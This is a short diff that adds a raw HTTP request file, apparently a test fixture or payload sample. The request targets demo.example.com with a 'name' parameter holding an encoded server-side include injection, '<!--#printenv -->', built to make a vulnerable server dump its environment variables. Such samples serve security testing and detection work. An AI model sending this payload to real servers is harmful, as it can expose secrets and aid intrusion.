@@ -1,0 +1,4 @@
+GET /a?name=\u003C!--%23printenv%20--\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
